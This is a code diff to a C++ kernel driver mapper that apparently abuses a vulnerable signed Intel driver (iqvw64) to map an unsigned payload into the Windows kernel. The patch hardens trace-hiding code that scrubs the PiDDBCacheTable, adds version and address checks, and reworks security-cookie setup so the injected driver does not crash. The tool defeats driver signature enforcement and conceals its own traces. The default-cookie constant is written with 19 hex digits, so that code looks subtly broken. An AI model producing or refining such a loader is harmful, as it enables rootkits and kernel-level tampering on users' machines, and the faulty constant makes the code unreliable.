@@ -481,6 +481,19 @@ struct KernelApi {
         return result;
     }
 
+    bool moduleBounds(uint64_t moduleBase, uint64_t *end) const
+    {
+        uint8_t headers[0x800];
+        if (!moduleBase || !end || !io.kernelRead(moduleBase, headers, sizeof(headers))) return false;
+        if (rd16(headers) != 0x5A4D) return false;
+        uint32_t peOff = rd32(headers + 0x3C);
+        if ((uint64_t)peOff + 0x54 > sizeof(headers) || rd32(headers + peOff) != 0x00004550) return false;
+        uint32_t sizeOfImage = rd32(headers + peOff + 0x50);
+        if (sizeOfImage < 0x1000 || sizeOfImage > 0x8000000) return false;
+        *end = moduleBase + sizeOfImage;
+        return true;
+    }
+
     uint64_t resolveExport(uint64_t moduleBase, const char *name) const
     {
         if (!moduleBase || !name) return 0;
@@ -743,12 +756,29 @@ bool hideDriverName(const KernelApi &k, HANDLE device)
     return false;
 }
 
+ULONG windowsBuildNumber()
+{
+    static ULONG cached = 0;
+    if (cached) return cached;
+    HMODULE ntdll = GetModuleHandleW(L"ntdll.dll");
+    using RtlGetNtVersionNumbersFn = void(NTAPI *)(PDWORD, PDWORD, PDWORD);
+    auto fn = ntdll ? reinterpret_cast<RtlGetNtVersionNumbersFn>(GetProcAddress(ntdll, "RtlGetNtVersionNumbers"))
+                    : nullptr;
+    if (!fn) return 0;
+    DWORD major = 0, minor = 0, build = 0;
+    fn(&major, &minor, &build);
+    cached = build & 0xFFFF;
+    return cached;
+}
+
 /* Best-effort removal of the temporary service from PiDDBCacheTable. The byte
-   patterns are Windows-build specific; if they do not match, the phase simply
-   continues (the original does the same). */
+   patterns are Windows-build specific; if they do not match, or on 24H2+ where
+   the kernel code they were taken from changed, the phase simply continues
+   (the original does the same). */
 void cleanupDriverCacheEntry(const KernelApi &k, const std::vector<uint8_t> &iqvw64, const std::wstring &tempPath)
 {
     if (!k.ntoskrnl || iqvw64.size() < 0x40) return;
+    if (windowsBuildNumber() >= 26100) return;
     static const char kMask1[] = "xxxxxx????xxxxx????xxx????xxxxx????x????xx?x";
     static const uint8_t kPat1[] = {0x8b, 0xd8, 0x85, 0xc0, 0x0f, 0x88, 0, 0, 0, 0, 0x65, 0x48,
                                     0x8b, 0x04, 0x25, 0, 0, 0, 0, 0x66, 0xff, 0x88, 0, 0, 0, 0,
@@ -796,6 +826,12 @@ void cleanupDriverCacheEntry(const KernelApi &k, const std::vector<uint8_t> &iqv
         if (readDword(m + 2 + 6, disp)) tableAddr = m + 2 + 0x0a + (int64_t)(int32_t)disp;
     }
     if (!lockAddr || !tableAddr) return;
+
+    /* Only touch the cache table when both pattern-derived addresses land
+       inside ntoskrnl. */
+    uint64_t ntEnd = 0;
+    if (!k.moduleBounds(k.ntoskrnl, &ntEnd)) return;
+    if (lockAddr < k.ntoskrnl || lockAddr >= ntEnd || tableAddr < k.ntoskrnl || tableAddr >= ntEnd) return;
 
     uint64_t pAcquire = k.resolveExport(k.ntoskrnl, "ExAcquireResourceExclusiveLite");
     uint64_t pRelease = k.resolveExport(k.ntoskrnl, "ExReleaseResourceLite");
@@ -933,6 +969,52 @@ bool applyRelocations(const PeInfo &pe, std::vector<uint8_t> &local, int64_t del
         offset += blockSize;
     }
     return true;
+}
+
+constexpr uint64_t kDefaultSecurityCookie = 0x00000002B992DDFA232ULL;
+
+uint64_t freshSecurityCookie()
+{
+    uint8_t bytes[8];
+    wraith_random_bytes(bytes, sizeof(bytes));
+    uint64_t value = 0;
+    std::memcpy(&value, bytes, sizeof(value));
+    value ^= ((uint64_t)GetCurrentProcessId() << 32) ^ (uint64_t)GetCurrentThreadId() ^ GetTickCount64();
+    if (value == 0 || value == kDefaultSecurityCookie) value ^= 0x9E3779B97F4A7C15ULL;
+    return value;
+}
+
+/* A manual-mapped image needs its __security_cookie initialized: MSVC driver
+   startup fast-fails (int 0x29, FAST_FAIL_GS_COOKIE_INIT) when the cookie still
+   holds the linker default. The load config directory stores the cookie's
+   address, not its value. */
+void initializeSecurityCookie(const PeInfo &pe, std::vector<uint8_t> &local, uint64_t kernelBase)
+{
+    if (!pe.loadcfgRva || (uint64_t)pe.loadcfgRva + 0x60 > local.size()) return;
+    uint64_t fieldRva = (uint64_t)pe.loadcfgRva + 0x58;
+    uint64_t field = rd64(local.data() + fieldRva);
+    if (field == kDefaultSecurityCookie) {
+        uint64_t value = freshSecurityCookie();
+        std::memcpy(local.data() + fieldRva, &value, 8);
+        return;
+    }
+    uint64_t cookieOff = 0;
+    if (field >= kernelBase && field - kernelBase < local.size()) {
+        cookieOff = field - kernelBase;
+    } else if (field >= pe.imageBase && field - pe.imageBase < local.size()) {
+        cookieOff = field - pe.imageBase;
+    } else if (field != 0 && field < local.size()) {
+        cookieOff = field;
+    }
+    if (cookieOff == 0 || cookieOff + 8 > local.size()) return;
+    uint64_t current = rd64(local.data() + cookieOff);
+    if (current != kDefaultSecurityCookie && current != 0) return;
+    uint64_t value = freshSecurityCookie();
+    std::memcpy(local.data() + cookieOff, &value, 8);
+    if (cookieOff + 16 <= local.size() && rd64(local.data() + cookieOff + 8) == ~kDefaultSecurityCookie) {
+        uint64_t complement = ~value;
+        std::memcpy(local.data() + cookieOff + 8, &complement, 8);
+    }
 }
 
 bool resolveImports(const KernelApi &k, const PeInfo &pe, std::vector<uint8_t> &local, std::string *missing)
@@ -1161,16 +1243,7 @@ bool VulnerableLoader::mapPayload(const std::vector<uint8_t> &image, const std::
 
     int64_t delta = (int64_t)(kernelBase - pe.imageBase);
     if (!applyRelocations(pe, local, delta)) return failWith("relocation failed");
-
-    if (pe.loadcfgRva && (uint64_t)pe.loadcfgRva + 0x60 <= local.size()) {
-        uint64_t cookieRva = pe.loadcfgRva + 0x58;
-        uint64_t cookie = rd64(local.data() + cookieRva);
-        if (cookie == 0x00000002B992DDFA232ULL) {
-            uint64_t value = ((uint64_t)GetCurrentProcessId() ^ (uint64_t)GetCurrentThreadId() ^ 0x00000002B992DDFA232ULL);
-            if (value == 0x00000002B992DDFA232ULL) value = 0x00000002B992DDFA233ULL;
-            std::memcpy(local.data() + cookieRva, &value, 8);
-        }
-    }
+    initializeSecurityCookie(pe, local, kernelBase);
 
     std::string missing;
     if (!resolveImports(k, pe, local, &missing)) {
